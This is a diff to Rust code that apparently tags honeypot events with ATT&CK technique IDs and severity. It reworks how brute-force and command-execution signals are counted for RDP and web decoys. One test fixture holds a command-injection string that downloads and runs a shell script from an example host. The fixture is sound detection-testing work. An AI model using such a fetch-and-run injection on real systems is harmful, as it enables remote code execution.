@@ -31,20 +31,28 @@ pub fn promote_attck_technique_fields(persona: &str, e: &mut Value) -> bool {
 
     let user = str(e, "canonical_user");
     let pass = str(e, "canonical_pass");
-    let has_creds = !user.is_empty() || !pass.is_empty();
+    // An RDP cookie only names a user, before any password or authentication
+    // (#5051): a claimed name, no credential and no login attempt.
+    let has_creds = persona != "rdp-honeypot" && (!user.is_empty() || !pass.is_empty());
     // #1611 workstream D: the legacy dashboard heuristic tags T1110 on
     // IsLogin || HasCredential, not credential-presence alone — an empty-
     // password login *attempt* (the overwhelming majority of cowrie's own
     // login.failed traffic) is exactly the brute-force signal this
     // technique names, and was previously invisible here whenever the
     // password happened to be blank.
-    if has_creds || is_login_attempt(persona, e) {
+    if has_creds || is_login_attempt(e) {
         ids.push("T1110".to_string());
     }
 
     let command = str(e, "canonical_command");
     if !command.is_empty() {
-        ids.push(attck_command_technique(&command).to_string());
+        // A web decoy keeps a request's body as canonical_command, for
+        // searching (#3559). A body is no command: only one that names a
+        // shell or a downloader is a try at running something.
+        let technique = attck_command_technique(&command);
+        if technique != "T1059" || !command_is_request_body(persona) {
+            ids.push(technique.to_string());
+        }
     }
 
     let lower_command = command.to_lowercase();
@@ -90,8 +98,18 @@ pub fn promote_attck_technique_fields(persona: &str, e: &mut Value) -> bool {
     if ids.is_empty() {
         return false;
     }
-    e["canonical_attck_techniques"] = Value::from(unique_attck_ids(ids));
+    let ids = unique_attck_ids(ids);
+    if let Some(severity) = super::severity::rate(persona, e, &ids) {
+        e["canonical_severity"] = Value::from(severity);
+    }
+    e["canonical_attck_techniques"] = Value::from(ids);
     true
+}
+
+/// Sensors whose canonical_command is the body of an HTTP request
+/// (canonical.rs), not something typed into a shell or a protocol console.
+pub(super) fn command_is_request_body(persona: &str) -> bool {
+    matches!(persona, "cisco-asa-honeypot" | "citrix-honeypot" | "tanner")
 }
 
 /// True for a login event/attempt regardless of whether credentials ended
@@ -99,18 +117,12 @@ pub fn promote_attck_technique_fields(persona: &str, e: &mut Value) -> bool {
 /// gate for T1110, which credential-presence alone under-counts (cowrie
 /// logs login.failed with an empty password far more often than a
 /// populated one).
-fn is_login_attempt(persona: &str, e: &Value) -> bool {
+fn is_login_attempt(e: &Value) -> bool {
     let eventid = str(e, "eventid");
     if eventid.starts_with("cowrie.login.") || eventid == "cowrie.telnet.exploit_success" {
         return true;
     }
-    if str(e, "event") == "login" || str(e, "event") == "auth_attempt" {
-        return true;
-    }
-    // rdp-honeypot's auth rides on a plain "connect" with a non-empty
-    // username (mstshash) — no dedicated login/auth_attempt kind of its
-    // own, matching workstream C's own logins_filter() precedent.
-    persona == "rdp-honeypot" && str(e, "event") == "connect" && e.get("username").and_then(Value::as_str).is_some_and(|u| !u.is_empty())
+    str(e, "event") == "login" || str(e, "event") == "auth_attempt"
 }
 
 /// True for any event this worker already knows is an ICS protocol
@@ -234,6 +246,17 @@ mod tests {
     }
 
     #[test]
+    fn a_posted_form_is_no_command_execution() {
+        let mut e = json!({"event": "post", "path": "/+webvpn+/index.html", "canonical_command": "username=info&password=x"});
+        promote_attck_technique_fields("cisco-asa-honeypot", &mut e);
+        assert!(!e["canonical_attck_techniques"].to_string().contains("T1059"), "{e}");
+        let mut e = json!({"canonical_command": "x=;wget http://192.0.2.7/a.sh;/bin/sh a.sh"});
+        promote_attck_technique_fields("cisco-asa-honeypot", &mut e);
+        assert_eq!(e["canonical_attck_techniques"], json!(["T1059.004", "T1105"]));
+        assert_eq!(e["canonical_severity"], "medium", "tried in a request, not run in a shell");
+    }
+
+    #[test]
     fn empty_password_login_attempt_still_promotes_t1110() {
         let mut e = json!({"eventid": "cowrie.login.failed", "username": "root", "password": ""});
         assert!(promote_attck_technique_fields("cowrie", &mut e));
@@ -241,10 +264,10 @@ mod tests {
     }
 
     #[test]
-    fn rdp_connect_with_username_promotes_t1110() {
-        let mut e = json!({"event": "connect", "username": "mstshash-abc"});
-        assert!(promote_attck_technique_fields("rdp-honeypot", &mut e));
-        assert_eq!(e["canonical_attck_techniques"], json!(["T1110"]));
+    fn an_rdp_connection_that_only_names_a_user_is_no_brute_force() {
+        let mut e = json!({"event": "connect", "username": "abc", "canonical_user": "abc"});
+        assert!(!promote_attck_technique_fields("rdp-honeypot", &mut e));
+        assert!(e.get("canonical_attck_techniques").is_none());
     }
 
     #[test]
